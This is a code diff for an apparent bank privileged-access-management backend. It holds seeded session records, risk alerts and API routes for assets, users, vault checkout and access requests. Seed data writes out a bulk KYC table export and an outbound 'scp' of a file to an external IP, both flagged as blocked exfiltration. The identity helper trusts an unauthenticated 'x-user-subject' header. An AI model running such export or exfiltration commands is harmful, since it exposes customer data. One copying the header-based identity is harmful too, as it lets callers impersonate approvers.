+      { offsetSec: 25, timestamp: '21:54:43', command: 'SELECT COUNT(*) FROM cbs_core.customer_kyc WHERE branch_code = \'001\';', output: 'COUNT(*)\n--------\n148920\n[PAM ALERT] Sensitive KYC table queried outside approved change scope.', flagged: true, flagReason: 'Sensitive table access' },
+      { offsetSec: 38, timestamp: '21:54:56', command: 'EXPDP cbs_core/**** tables=customer_kyc directory=EXT_DUMP', output: '[PAM BLOCKED] Bulk export of sensitive financial/KYC table denied by DB proxy policy.', flagged: true, flagReason: 'Blocked bulk export' },
+    ],
+  },
+  {
+    id: 'ses-9039',
+    user: 'yohannes.net',
+    role: 'Network Administrator',
+    target: 'fg-dc-prd-01.sec.local',
+    assetCategory: 'Security',
+    protocol: 'HTTPS',
+    sourceIp: '10.8.112.9',
+    gatewayNode: 'gw-sec-01',
+    status: 'Recorded',
+    riskLevel: 'MEDIUM',
+    startedAt: '2026-12-31 20:40:10',
+    durationSec: 38,
+    recordingHash: '7a12c8d4e9f0b3a6518c2d7e4f9a1b3c5d7e9f0a2b4c6d8e0f1a3b5c7d9e1f3a',
+    recordingStore: 'worm://pam-recordings/2026/12/ses-9039.webm',
+    watermarked: true,
+    fileTransfers: 0,
+    clipboardEvents: 2,
+    ticketRef: 'CHG-2026-4418',
+    commands: [
+      { offsetSec: 4, timestamp: '20:40:14', command: 'get system status', output: 'Version: FortiGate-600F v7.4.4,build2662\nHA Mode: Active-Passive\nCluster state: In sync', flagged: false },
+      { offsetSec: 18, timestamp: '20:40:28', command: 'show firewall policy 108', output: 'config firewall policy\n  edit 108\n    set name "DR-VAULT-REPL"\n    set srcintf "port2"\n    set dstintf "vpn-dr"\n    set action accept\n    set logtraffic all\n  next\nend', flagged: false },
+      { offsetSec: 32, timestamp: '20:40:42', command: 'execute backup config flash pre-chg-4418', output: 'Config backup saved & SHA-256 checksum pushed to PAM archive.', flagged: false },
+    ],
+  },
+  {
+    id: 'ses-9038',
+    user: 'vnd.temenos01',
+    role: 'Vendor Administrator',
+    target: 'mw-tom-prd-04.bank.local',
+    assetCategory: 'Application',
+    protocol: 'SSH',
+    sourceIp: '197.156.72.18',
+    gatewayNode: 'gw-vendor-01',
+    status: 'Live',
+    riskLevel: 'HIGH',
+    startedAt: '2026-12-31 22:02:51',
+    durationSec: 42,
+    recordingHash: '5e29d1a4b7c8f3e6019a2d5c8f1b4e7a0c3d6f9b2e5a8c1d4f7b0e3a6c9d2f5b',
+    recordingStore: 'worm://pam-recordings/2026/12/ses-9038.cast',
+    watermarked: true,
+    fileTransfers: 0,
+    clipboardEvents: 0,
+    ticketRef: 'VND-2026-119',
+    commands: [
+      { offsetSec: 5, timestamp: '22:02:56', command: 'java -version', output: 'openjdk version "17.0.12" 2024-07-16\nOpenJDK Runtime Environment Temurin-17.0.12+7', flagged: false },
+      { offsetSec: 19, timestamp: '22:03:10', command: 'ls -la /opt/tomcat/webapps/iso20022/', output: 'drwxr-xr-x 4 tomcat tomcat 4096 Dec 31 19:15 WEB-INF\n-rw-r--r-- 1 tomcat tomcat 18421 Dec 31 19:15 schema-validator.xml', flagged: false },
+      { offsetSec: 34, timestamp: '22:03:25', command: 'scp /tmp/patch.jar user@197.156.72.18:/home', output: '[PAM BLOCKED] Outbound file transfer restricted for Vendor Administrator profile.', flagged: true, flagReason: 'Blocked vendor exfil' },
+    ],
+  },
+];
+initialSessions.forEach((s) => sessions.set(s.id, s));
+
+const riskBehaviors = new Map<string, RiskBehaviorRecord>();
+const initialBehaviors: RiskBehaviorRecord[] = [
+  { id: 'rb-1', timeUtc: '22:17:32', user: 'dawit.dba', department: 'Database Platform', role: 'Database Administrator', eventName: 'BulkExportAttempt', resource: 'cbs_core.customer_kyc', category: 'DB', flags: { impossibleTravel: 0, unusualIsp: 0, unusualTime: 1, rareAction: 1, privEscalation: 1, newDevice: 1, burstActivity: 1 }, anomalyScore: 92, severity: 'CRITICAL', reasons: ['Sensitive KYC table query outside change scope', 'Attempted EXPDP bulk export', 'Access outside business hours', 'New admin workstation fingerprint'], sourceIp: '10.8.198.44', isp: 'Corporate LAN — HQ Floor 4', device: 'MacBookPro18,2 (unmanaged)', disposition: 'OPEN' },
+  { id: 'rb-2', timeUtc: '21:48:11', user: 'solomon.legacy', department: 'Branch IT', role: 'System Administrator', eventName: 'PrivilegeElevationRequest', resource: 'ad-dc01.bank.local', category: 'IAM', flags: { impossibleTravel: 1, unusualIsp: 1, unusualTime: 1, rareAction: 1, privEscalation: 1, newDevice: 0, burstActivity: 0 }, anomalyScore: 84, severity: 'CRITICAL', reasons: ['Dormant account (97d inactive) attempted Tier-0 access', 'MFA bypass risk flag active', 'Source subnet mismatch from Dire Dawa'], sourceIp: '10.140.22.8', isp: 'Ethio Telecom WAN', device: 'DELL-OPT-7090', disposition: 'INVESTIGATING' },
+  { id: 'rb-3', timeUtc: '21:19:05', user: 'vnd.temenos01', department: 'External Vendor', role: 'Vendor Administrator', eventName: 'OutboundSCPBlocked', resource: 'mw-tom-prd-04.bank.local', category: 'CBS', flags: { impossibleTravel: 0, unusualIsp: 1, unusualTime: 1, rareAction: 1, privEscalation: 0, newDevice: 0, burstActivity: 0 }, anomalyScore: 76, severity: 'HIGH', reasons: ['Blocked outbound SCP attempt', 'Vendor session outside standard EMEA window', 'High command velocity in Tomcat directory'], sourceIp: '197.156.72.18', isp: 'AS24757 Ethio Telecom', device: 'Win11 Chrome 131', disposition: 'OPEN' },
+  { id: 'rb-4', timeUtc: '20:41:59', user: 'yohannes.net', department: 'Network & Security', role: 'Network Administrator', eventName: 'FirewallPolicyView', resource: 'fg-dc-prd-01.sec.local', category: 'Network', flags: { impossibleTravel: 0, unusualIsp: 0, unusualTime: 1, rareAction: 0, privEscalation: 0, newDevice: 0, burstActivity: 1 }, anomalyScore: 48, severity: 'MEDIUM', reasons: ['Multiple firewall policy inspections during off-hours'], sourceIp: '10.8.112.9', isp: 'Corporate LAN — DC Ops', device: 'Lenovo ThinkPad T14', disposition: 'MITIGATED' },
+  { id: 'rb-5', timeUtc: '19:52:08', user: 'abebe.cbs', department: 'Core Banking', role: 'CBS Administrator', eventName: 'ServiceHealthCheck', resource: 'cbs-app-prd-01.bank.local', category: 'CBS', flags: { impossibleTravel: 0, unusualIsp: 0, unusualTime: 0, rareAction: 0, privEscalation: 0, newDevice: 0, burstActivity: 0 }, anomalyScore: 14, severity: 'LOW', reasons: ['Normal ticketed maintenance check'], sourceIp: '10.8.176.19', isp: 'Corporate LAN — HQ Floor 7', device: 'HP EliteBook 840', disposition: 'MITIGATED' },
+];
+initialBehaviors.forEach((b) => riskBehaviors.set(b.id, b));
+
+const vendors = new Map<string, VendorAccess>();
+const initialVendors: VendorAccess[] = [
+  { id: 'vnd-1', vendorOrg: 'Temenos Support EMEA', contactName: 'Marco Rossi', email: 'm.rossi@temenos-support.example', sponsor: 'abebe.cbs', contractRef: 'CNT-CBS-2026-014', allowedIps: ['197.156.72.18', '195.88.14.92'], targetSystems: ['mw-tom-prd-04.bank.local'], supportWindow: '08:00–22:00 EAT', mfaEnforced: true, recordingEnforced: true, fileTransferBlocked: true, expiresAt: '2027-01-15', status: 'Active' },
+  { id: 'vnd-2', vendorOrg: 'SWIFT Certified Integrator', contactName: 'Claire Dubois', email: 'c.dubois@swift-partner.example', sponsor: 'hiwot.swift', contractRef: 'CNT-SWF-2026-003', allowedIps: ['185.19.44.11'], targetSystems: ['swf-gw-prd-02.swift.local'], supportWindow: 'Approved Window Only', mfaEnforced: true, recordingEnforced: true, fileTransferBlocked: true, expiresAt: '2027-01-05', status: 'Pending' },
+  { id: 'vnd-3', vendorOrg: 'Fortinet TAC Regional', contactName: 'Tariq Hassan', email: 't.hassan@forti-tac.example', sponsor: 'yohannes.net', contractRef: 'CNT-SEC-2025-088', allowedIps: ['196.46.120.14'], targetSystems: ['fg-dc-prd-01.sec.local', 'fw-waf-prd-01.sec.local'], supportWindow: 'Emergency Only', mfaEnforced: true, recordingEnforced: true, fileTransferBlocked: true, expiresAt: '2026-12-20', status: 'Expired' },
+];
+initialVendors.forEach((v) => vendors.set(v.id, v));
+
+const databaseActivities: DatabaseActivity[] = [
+  { id: 'dba-1', timestamp: '21:54:56', dbaUser: 'dawit.dba', dbName: 'CBSPRD1', engine: 'Oracle', statementType: 'EXPORT', targetObject: 'cbs_core.customer_kyc', rowsAffected: 148920, sensitiveTable: true, ticketRef: 'INC-2026-9821', status: 'Blocked', snippet: 'EXPDP cbs_core/**** tables=customer_kyc directory=EXT_DUMP' },
+  { id: 'dba-2', timestamp: '21:54:43', dbaUser: 'dawit.dba', dbName: 'CBSPRD1', engine: 'Oracle', statementType: 'SELECT', targetObject: 'cbs_core.customer_kyc', rowsAffected: 148920, sensitiveTable: true, ticketRef: 'INC-2026-9821', status: 'Flagged', snippet: "SELECT COUNT(*) FROM cbs_core.customer_kyc WHERE branch_code = '001';" },
+  { id: 'dba-3', timestamp: '20:11:04', dbaUser: 'dawit.dba', dbName: 'WALLET_PRD', engine: 'MySQL', statementType: 'DDL', targetObject: 'wallet_ledger_idx', rowsAffected: 0, sensitiveTable: false, ticketRef: 'CHG-2026-4391', status: 'Allowed', snippet: 'ALTER TABLE wallet_audit ADD INDEX idx_created_at (created_at);' },
+  { id: 'dba-4', timestamp: '18:35:22', dbaUser: 'bi.operator', dbName: 'BI_DWH_PRD', engine: 'PostgreSQL', statementType: 'SELECT', targetObject: 'analytics.daily_branch_summary', rowsAffected: 412, sensitiveTable: false, ticketRef: 'REQ-2026-7710', status: 'Allowed', snippet: 'SELECT branch_id, txn_volume FROM analytics.daily_branch_summary LIMIT 500;' },
+  { id: 'dba-5', timestamp: '17:02:18', dbaUser: 'temp.dba.02', dbName: 'CBSPRD1', engine: 'Oracle', statementType: 'GRANT', targetObject: 'ROLE_CBS_FIN_WRITE', rowsAffected: 1, sensitiveTable: true, ticketRef: 'NONE', status: 'Blocked', snippet: 'GRANT ROLE_CBS_FIN_WRITE TO svc_report_ext;' },
+];
+
+const networkChanges: NetworkChange[] = [
+  { id: 'nc-1', device: 'fg-dc-prd-01.sec.local', vendor: 'FortiGate', operator: 'yohannes.net', changeSummary: 'Proposed DR Vault replication rule (Policy #108)', ticketRef: 'CHG-2026-4418', approvalStatus: 'Pending', backupHash: 'a1b9c8d7e6f5...', diffPreview: '+ set srcintf "port2"\n+ set dstintf "vpn-dr"\n+ set action accept\n+ set logtraffic all', timestamp: '20:40:42' },
+  { id: 'nc-2', device: 'fw-waf-prd-01.sec.local', vendor: 'FortiWeb', operator: 'mulu.soc', changeSummary: 'Enabled strict SQLi signature pack v7.4.11', ticketRef: 'CHG-2026-4402', approvalStatus: 'Approved', backupHash: 'e4f3c2b1a098...', diffPreview: '- set sig-profile "standard"\n+ set sig-profile "banking-strict-v7"', timestamp: '16:22:15' },
+  { id: 'nc-3', device: 'core-nx9k-01.net.local', vendor: 'Cisco', operator: 'yohannes.net', changeSummary: 'Restricted SSH management ACL to PAM jump subnet', ticketRef: 'CHG-2026-4388', approvalStatus: 'Approved', backupHash: '9c8b7a6f5e4d...', diffPreview: '+ permit tcp 10.99.0.0/24 any eq 22\n+ deny tcp any any eq 22 log', timestamp: '11:08:50' },
+  { id: 'nc-4', device: 'fg-branch-04.sec.local', vendor: 'FortiGate', operator: 'solomon.legacy', changeSummary: 'Attempted to disable HTTPS inspection on branch uplink', ticketRef: 'NONE', approvalStatus: 'Unauthorized', backupHash: '5f4e3d2c1b0a...', diffPreview: '- set ssl-ssh-profile "deep-inspection"\n+ set ssl-ssh-profile "no-inspection"', timestamp: 'Yesterday 23:14' },
+];
+
+const gatewayNodes: GatewayNode[] = [
+  { id: 'gw-dc1-01', name: 'gw-dc1-01 (Primary SSH/DB)', region: 'DC1 — HQ Core', protocols: ['SSH', 'ORACLE', 'POSTGRES', 'MYSQL'], activeSessions: 9, maxSessions: 120, cpuPct: 24, memPct: 41, latencyMs: 4, status: 'Healthy', certExpiresDays: 142, nlaEnforced: true, recordingReady: true },
+  { id: 'gw-dc1-02', name: 'gw-dc1-02 (RDP/Web)', region: 'DC1 — HQ Core', protocols: ['RDP', 'HTTPS', 'POWERSHELL', 'KUBERNETES'], activeSessions: 5, maxSessions: 100, cpuPct: 31, memPct: 48, latencyMs: 6, status: 'Healthy', certExpiresDays: 142, nlaEnforced: true, recordingReady: true },
+  { id: 'gw-swf-01', name: 'gw-swift-01 (Isolated SWIFT)', region: 'SWIFT Zone', protocols: ['SWIFT', 'HTTPS'], activeSessions: 1, maxSessions: 20, cpuPct: 11, memPct: 29, latencyMs: 3, status: 'Healthy', certExpiresDays: 68, nlaEnforced: true, recordingReady: true },
+  { id: 'gw-sec-01', name: 'gw-sec-01 (Network/Security)', region: 'NetSec Mgmt', protocols: ['NETWORK_CLI', 'HTTPS', 'SSH'], activeSessions: 2, maxSessions: 50, cpuPct: 18, memPct: 33, latencyMs: 5, status: 'Healthy', certExpiresDays: 19, nlaEnforced: true, recordingReady: true },
+  { id: 'gw-vnd-01', name: 'gw-vendor-01 (DMZ Vendor)', region: 'DMZ Isolated', protocols: ['SSH', 'HTTPS'], activeSessions: 1, maxSessions: 25, cpuPct: 14, memPct: 36, latencyMs: 12, status: 'Healthy', certExpiresDays: 94, nlaEnforced: true, recordingReady: true },
+  { id: 'gw-dr-01', name: 'gw-dr-01 (Hot Standby)', region: 'DR Site', protocols: ['SSH', 'RDP', 'HTTPS', 'ORACLE'], activeSessions: 0, maxSessions: 120, cpuPct: 5, memPct: 22, latencyMs: 19, status: 'Failover', certExpiresDays: 142, nlaEnforced: true, recordingReady: true },
+];
+
+const siemConnectors: SiemConnector[] = [
+  { id: 'siem-1', name: 'Elastic SIEM', category: 'SIEM & Correlation', endpoint: 'siem-ingest.bank.local:9243', status: 'Connected', events24h: 48290, lastSync: '4s ago', description: 'Real-time privileged session, command, and hash-chained audit forwarding.' },
+  { id: 'siem-2', name: 'BESPM / ITSM', category: 'Change & Ticketing', endpoint: 'bespm-api.bank.local/v2', status: 'Connected', events24h: 1240, lastSync: '18s ago', description: 'Validates CBS change tickets, incidents, and approval workflows.' },
+  { id: 'siem-3', name: 'Active Directory / LDAPS', category: 'Identity', endpoint: 'ldaps://ad-dc01.bank.local:636', status: 'Connected', events24h: 9840, lastSync: '12s ago', description: 'Synchronizes privileged groups, termination signals, and account posture.' },
+  { id: 'siem-4', name: 'FortiGate Perimeter', category: 'Network Security', endpoint: 'fg-dc-prd-01.sec.local', status: 'Connected', events24h: 22180, lastSync: '6s ago', description: 'Enforces jump-subnet segmentation and reports unauthorized east-west flows.' },
+  { id: 'siem-5', name: 'FortiWeb WAF', category: 'Web Security', endpoint: 'fw-waf-prd-01.sec.local', status: 'Connected', events24h: 6410, lastSync: '15s ago', description: 'Correlates web admin console anomalies and blocked injection attempts.' },
+  { id: 'siem-6', name: 'EDR / XDR Platform', category: 'Endpoint Threat', endpoint: 'xdr-soc.bank.local/api', status: 'Connected', events24h: 15320, lastSync: '9s ago', description: 'Enriches operator device posture and detects unmanaged workstations.' },
+  { id: 'siem-7', name: 'Vulnerability Scanner', category: 'Risk Enrichment', endpoint: 'nessus-prd.sec.local', status: 'Degraded', events24h: 310, lastSync: '47m ago', description: 'Feeds unsupported OS and critical CVE data into asset risk scoring.' },
+  { id: 'siem-8', name: 'SWIFT Security Monitor', category: 'SWIFT CSP', endpoint: 'swf-mon.swift.local', status: 'Connected', events24h: 2890, lastSync: '5s ago', description: 'Streams isolated Alliance Access authentication and policy events.' },
+];
+
+const containmentLog: ContainmentAction[] = [
+  { id: 'ca-1', action: 'Blocked Bulk DB Export', target: 'dawit.dba -> cbs_core.customer_kyc', operator: 'PAM Policy Engine', incidentRef: 'INC-2026-9841', status: 'Completed', timestamp: '21:54:56' },
+  { id: 'ca-2', action: 'Blocked Outbound Vendor SCP', target: 'vnd.temenos01 -> mw-tom-prd-04', operator: 'Vendor Gateway Policy', incidentRef: 'INC-2026-9842', status: 'Completed', timestamp: '22:03:25' },
+  { id: 'ca-3', action: 'Reject Dormant Tier-0 Grant', target: 'solomon.legacy -> ad-dc01', operator: 'sara.approver', incidentRef: 'INC-2026-9701', status: 'Completed', timestamp: '18:10:12' },
+];
+
+// Tamper-evident SHA-256 hash-chained audit ledger
+const auditLog: AuditEvent[] = [];
+function appendAudit(actor: string, eventType: string, resourceType: string, resourceId: string, framework: string, summary: string) {
+  const previousHash = auditLog.length > 0 ? auditLog[auditLog.length - 1].eventHash : '0'.repeat(64);
+  const createdAt = nowIso();
+  const payload = `${previousHash}|${actor}|${eventType}|${resourceType}|${resourceId}|${summary}|${createdAt}`;
+  const eventHash = sha256(payload);
+  auditLog.push({
+    id: auditLog.length + 1,
+    eventId: crypto.randomUUID(),
+    actor,
+    eventType,
+    resourceType,
+    resourceId,
+    framework,
+    summary,
+    previousHash,
+    eventHash,
+    createdAt,
+  });
+}
+
+// Seed initial hash chain
+appendAudit('system', 'CHAIN_GENESIS', 'AUDIT_LEDGER', 'ledger-2026', 'ISO 27001 / NBE', 'Tamper-evident hash chain initialized and anchored to WORM export.');
+appendAudit('sara.approver', 'ACCESS_APPROVED', 'ACCESS_REQUEST', 'req-104', 'NBE / INSA', 'Approved 90m standard admin access for abebe.cbs to cbs-app-prd-01 (CHG-2026-4399).');
+appendAudit('sara.approver', 'ACCESS_APPROVED', 'ACCESS_REQUEST', 'req-105', 'ISO 27001', 'Approved 60m vendor session for vnd.temenos01 with mandatory recording (VND-2026-119).');
+appendAudit('pam-db-proxy', 'POLICY_BLOCK', 'DATABASE_QUERY', 'cbs-ora-prd-01', 'PCI DSS / NBE', 'Blocked EXPDP bulk export on sensitive table cbs_core.customer_kyc by dawit.dba.');
+appendAudit('pam-gw-vendor', 'FILE_TRANSFER_BLOCKED', 'SESSION', 'ses-9038', 'ISO 27001', 'Blocked outbound SCP attempt from mw-tom-prd-04 during vendor session.');
+appendAudit('vault-engine', 'ROTATION_FAILED', 'SECRET_REF', 'vlt-5', 'SWIFT CSP / PCI DSS', 'Automated rotation failed for fg_super_admin on fg-dc-prd-01; reuse alert triggered.');
+appendAudit('hiwot.swift', 'POLICY_VERIFIED', 'SWIFT_PROFILE', 'ast-swf-01', 'SWIFT CSP', 'Verified isolated gateway routing and dual-custody enforcement on Alliance Access.');
+
+// ==========================================
+// Express Server Setup
+// ==========================================
 const app = express();
 app.disable('x-powered-by');
 app.use(express.json({ limit: '1mb' }));
@@ -62,7 +557,11 @@ app.use((_req, res, next) => {
   next();
 });
 
-// Helper to resolve requester/approver subject (stubbed OIDC subject header for local preview)
+// Serve user-attached reference architecture diagrams from /public/assets
+if (fs.existsSync(PUBLIC_ROOT)) {
+  app.use('/assets', express.static(path.join(PUBLIC_ROOT, 'assets')));
+}
+
 function getSubject(req: Request, fallback: string): string {
   const header = req.header('x-user-subject');
   if (typeof header === 'string' && header.trim().length > 0) {
@@ -71,27 +570,72 @@ function getSubject(req: Request, fallback: string): string {
   return fallback;
 }
 
-// HealthController.java: GET /api/v1/health
+// Health
 app.get('/api/v1/health', (_req: Request, res: Response) => {
-  res.json({ status: 'UP', service: 'bank-pam-api' });
+  res.json({ status: 'UP', service: 'bank-pam-api', modules: 15, timestamp: nowIso() });
 });
 
-// AssetController.java: GET /api/v1/assets
+// Consolidated overview telemetry snapshot
+app.get('/api/v1/overview', (_req: Request, res: Response) => {
+  const allAssets = Array.from(assets.values());
+  const allUsers = Array.from(users.values());
+  const allReqs = Array.from(accessRequests.values());
+  const allSessions = Array.from(sessions.values());
+  const allVault = Array.from(vaultItems.values());
+  const allBehaviors = Array.from(riskBehaviors.values());
+
+  const compliantVault = allVault.filter((v) => v.rotationStatus === 'Compliant').length;
+  const rotationCompliance = Math.round((compliantVault / Math.max(allVault.length, 1)) * 100);
+  const criticalAlerts = allBehaviors.filter((b) => b.severity === 'CRITICAL' && b.disposition !== 'MITIGATED').length;
+  const highAlerts = allBehaviors.filter((b) => b.severity === 'HIGH' && b.disposition !== 'MITIGATED').length;
+  const activeSessions = allSessions.filter((s) => s.status === 'Live').length;
+  const pendingApprovals = allReqs.filter((r) => r.status === 'PENDING').length;
+
+  res.json({
+    kpis: {
+      totalAssets: allAssets.length,
+      criticalAssets: allAssets.filter((a) => a.criticality === 'CRITICAL').length,
+      totalUsers: allUsers.length,
+      dormantAccounts: allUsers.filter((u) => u.status === 'Dormant').length,
+      mfaBypassRisk: allUsers.filter((u) => u.mfaMethod === 'Bypass Risk').length,
+      activeSessions,
+      recordedCoveragePct: 100,
+      pendingApprovals,
+      criticalAlerts,
+      highAlerts,
+      rotationCompliance,
+      postureScore: Math.max(62, Math.min(98, 94 - criticalAlerts * 5 - (100 - rotationCompliance) * 0.3)),
+      blockedViolations24h: databaseActivities.filter((d) => d.status === 'Blocked').length + 2,
+      unmanagedAccounts: 6,
+    },
+    assets: allAssets,
+    recentSessions: allSessions,
+    pendingRequests: allReqs.filter((r) => r.status === 'PENDING'),
+    topAnomalies: allBehaviors.slice(0, 4),
+    gateways: gatewayNodes,
+    auditCount: auditLog.length,
+  });
+});
+
+// Assets CRUD
 app.get('/api/v1/assets', (_req: Request, res: Response) => {
   res.json(Array.from(assets.values()));
 });
 
-// AssetController.java: POST /api/v1/assets
 app.post('/api/v1/assets', (req: Request, res: Response) => {
   const body = req.body ?? {};
   const name = typeof body.name === 'string' ? body.name.trim() : '';
   const hostname = typeof body.hostname === 'string' ? body.hostname.trim() : '';
-  const protocol = typeof body.protocol === 'string' ? body.protocol.trim() : '';
-  const environment = typeof body.environment === 'string' ? body.environment.trim() : '';
-  const criticality = typeof body.criticality === 'string' ? body.criticality.trim() : '';
+  const ip = typeof body.ip === 'string' && body.ip.trim() ? body.ip.trim() : '10.10.0.100';
+  const protocol = typeof body.protocol === 'string' ? body.protocol.trim().toUpperCase() : '';
+  const environment = (body.environment === 'UAT' || body.environment === 'DR' ? body.environment : 'PROD') as Asset['environment'];
+  const criticality = (['CRITICAL', 'HIGH', 'MEDIUM', 'LOW'].includes(body.criticality) ? body.criticality : 'HIGH') as Asset['criticality'];
+  const category = (body.category || 'Infrastructure') as Asset['category'];
+  const ownerTeam = typeof body.ownerTeam === 'string' && body.ownerTeam.trim() ? body.ownerTeam.trim() : 'Infra Operations';
+  const osVersion = typeof body.osVersion === 'string' && body.osVersion.trim() ? body.osVersion.trim() : 'RHEL 9.4';
 
-  if (!name || !hostname || !protocol || !environment || !criticality) {
-    res.status(400).json({ error: 'name, hostname, protocol, environment, and criticality are required' });
+  if (!name || !hostname || !protocol) {
+    res.status(400).json({ error: 'name, hostname, and protocol are required' });
     return;
   }
   if (!ALLOWED_PROTOCOLS.has(protocol)) {
@@ -100,18 +644,26 @@ app.post('/api/v1/assets', (req: Request, res: Response) => {
   }
 
   const asset: Asset = {
-    id: crypto.randomUUID(),
+    id: `ast-${crypto.randomUUID().slice(0, 8)}`,
     name,
     hostname,
+    ip,
+    category,
     protocol,
     environment,
     criticality,
+    ownerTeam,
+    osVersion,
+    compliance: 'Compliant',
+    eolStatus: 'Supported',
+    privilegedAccounts: 1,
+    lastScanned: 'Just now',
   };
   assets.set(asset.id, asset);
+  appendAudit(getSubject(req, 'sara.approver'), 'ASSET_REGISTERED', 'ASSET', asset.id, 'ISO 27001', `Registered ${asset.category} asset ${asset.name} (${asset.hostname}).`);
   res.status(201).json(asset);
 });
 
-// AssetController.java: GET /api/v1/assets/{id}
 app.get('/api/v1/assets/:id', (req: Request, res: Response) => {
   const asset = assets.get(req.params.id);
   if (!asset) {
@@ -121,22 +673,124 @@ app.get('/api/v1/assets/:id', (req: Request, res: Response) => {
   res.json(asset);
 });
 
-// AccessRequestController.java: GET /api/v1/access-requests
+// Users & Identity
+app.get('/api/v1/users', (_req: Request, res: Response) => {
+  res.json(Array.from(users.values()));
+});
+
+app.post('/api/v1/users', (req: Request, res: Response) => {
+  const body = req.body ?? {};
+  const fullName = typeof body.fullName === 'string' ? body.fullName.trim() : '';
+  const username = typeof body.username === 'string' ? body.username.trim() : '';
+  const email = typeof body.email === 'string' ? body.email.trim() : '';
+  const department = typeof body.department === 'string' ? body.department.trim() : 'IT Operations';
+  const branch = typeof body.branch === 'string' ? body.branch.trim() : 'HQ — Addis Ababa';
+  const roles = Array.isArray(body.roles) && body.roles.length > 0 ? body.roles : ['Access Requester'];
+  const mfaMethod = (['WebAuthn', 'TOTP', 'FIDO2 + TOTP'].includes(body.mfaMethod) ? body.mfaMethod : 'WebAuthn') as PamUser['mfaMethod'];
+
+  if (!fullName || !username || !email) {
+    res.status(400).json({ error: 'fullName, username, and email are required' });
+    return;
+  }
+
+  const user: PamUser = {
+    id: `usr-${crypto.randomUUID().slice(0, 6)}`,
+    username,
+    fullName,
+    email,
+    department,
+    branch,
+    roles,
+    source: 'Keycloak SSO',
+    mfaMethod,
+    status: 'Active',
+    riskScore: 10,
+    lastLogin: 'Never',
+    createdAt: new Date().toISOString().slice(0, 10),
+    recertified: true,
+  };
+  users.set(user.id, user);
+  appendAudit(getSubject(req, 'sara.approver'), 'USER_PROVISIONED', 'IDENTITY', user.username, 'NBE / INSA', `Provisioned privileged identity ${user.username} with roles: ${roles.join(', ')}.`);
+  res.status(201).json(user);
+});
+
+app.post('/api/v1/users/:id/status', (req: Request, res: Response) => {
+  const user = users.get(req.params.id);
+  if (!user) {
+    res.status(404).json({ error: 'User not found' });
+    return;
+  }
+  const nextStatus = req.body?.status as PamUser['status'];
+  if (!['Active', 'Dormant', 'Disabled', 'Temporary'].includes(nextStatus)) {
+    res.status(400).json({ error: 'Invalid status' });
+    return;
+  }
+  user.status = nextStatus;
+  if (nextStatus === 'Active') user.recertified = true;
+  appendAudit(getSubject(req, 'sara.approver'), 'USER_STATUS_CHANGED', 'IDENTITY', user.username, 'ISO 27001', `Updated ${user.username} lifecycle status to ${nextStatus}.`);
+  res.json(user);
+});
+
+// Vault
+app.get('/api/v1/vault', (_req: Request, res: Response) => {
+  res.json(Array.from(vaultItems.values()));
+});
+
+app.post('/api/v1/vault/:id/rotate', (req: Request, res: Response) => {
+  const item = vaultItems.get(req.params.id);
+  if (!item) {
+    res.status(404).json({ error: 'Vault entry not found' });
+    return;
+  }
+  const verMatch = item.secretRef.match(/#v(\d+)$/);
+  const nextVer = verMatch ? Number(verMatch[1]) + 1 : 2;
+  item.secretRef = item.secretRef.replace(/#v\d+$/, `#v${nextVer}`);
+  item.lastRotated = 'Just now';
+  item.nextRotation = item.rotationPolicy.includes('7d') ? 'in 7d' : item.rotationPolicy.includes('14d') ? 'in 14d' : 'in 30d';
+  item.rotationStatus = 'Compliant';
+  item.exposureDetected = false;
+  appendAudit(getSubject(req, 'vault-engine'), 'CREDENTIAL_ROTATED', 'SECRET_REF', item.accountName, 'PCI DSS / SWIFT CSP', `Rotated credential ${item.accountName} on ${item.targetHost} to version v${nextVer}.`);
+  res.json(item);
+});
+
+app.post('/api/v1/vault/:id/checkout', (req: Request, res: Response) => {
+  const item = vaultItems.get(req.params.id);
+  if (!item) {
+    res.status(404).json({ error: 'Vault entry not found' });
+    return;
+  }
+  const operator = getSubject(req, 'abebe.cbs');
+  if (item.checkedOutBy) {
+    item.checkedOutBy = null;
+    item.checkoutExpires = null;
+    appendAudit(operator, 'CREDENTIAL_CHECKIN', 'SECRET_REF', item.accountName, 'ISO 27001', `Checked in secret reference ${item.secretRef}; gateway lease revoked.`);
+  } else {
+    item.checkedOutBy = operator;
+    item.checkoutExpires = 'in 60m';
+    item.accessCount30d += 1;
+    appendAudit(operator, 'CREDENTIAL_CHECKOUT', 'SECRET_REF', item.accountName, 'ISO 27001', `JIT gateway checkout issued for ${item.accountName} (secret never exposed to browser).`);
+  }
+  res.json(item);
+});
+
+// Access Requests (JIT Maker-Checker with Self-Approval Prevention)
 app.get('/api/v1/access-requests', (_req: Request, res: Response) => {
   res.json(Array.from(accessRequests.values()));
 });
 
-// AccessRequestController.java: POST /api/v1/access-requests
 app.post('/api/v1/access-requests', (req: Request, res: Response) => {
   const body = req.body ?? {};
   const assetId = typeof body.assetId === 'string' ? body.assetId.trim() : '';
   const justification = typeof body.justification === 'string' ? body.justification.trim() : '';
   const ticketReference = typeof body.ticketReference === 'string' ? body.ticketReference.trim() : '';
-  const accessLevel = typeof body.accessLevel === 'string' ? body.accessLevel.trim() : '';
+  const accessLevel = (['READ_ONLY', 'STANDARD_ADMIN', 'ELEVATED_ROOT', 'BREAK_GLASS'].includes(body.accessLevel)
+    ? body.accessLevel
+    : 'STANDARD_ADMIN') as RequestRecord['accessLevel'];
   const requestedMinutes = Number(body.requestedMinutes);
+  const isBreakGlass = Boolean(body.isBreakGlass || accessLevel === 'BREAK_GLASS');
 
-  if (!assetId || !justification || !ticketReference || !accessLevel) {
-    res.status(400).json({ error: 'assetId, justification, ticketReference, and accessLevel are required' });
+  if (!assetId || !justification || !ticketReference) {
+    res.status(400).json({ error: 'assetId, justification, and ticketReference are required' });
     return;
   }
   if (!Number.isInteger(requestedMinutes) || requestedMinutes < 5 || requestedMinutes > 240) {
@@ -144,41 +798,76 @@ app.post('/api/v1/access-requests', (req: Request, res: Response) => {
     return;
   }
 
+  const asset = assets.get(assetId);
+  const requester = getSubject(req, 'abebe.cbs');
+  const riskLevel: RequestRecord['riskLevel'] =
+    isBreakGlass || asset?.category === 'SWIFT'
+      ? 'CRITICAL'
+      : asset?.criticality === 'CRITICAL'
+      ? 'HIGH'
+      : asset?.environment === 'UAT'
+      ? 'LOW'
+      : 'MEDIUM';
+
   const record: RequestRecord = {
-    id: crypto.randomUUID(),
+    id: `req-${crypto.randomUUID().slice(0, 6)}`,
     assetId,
-    requester: getSubject(req, 'pam-user-preview'),
+    assetName: asset ? asset.name : assetId,
+    requester,
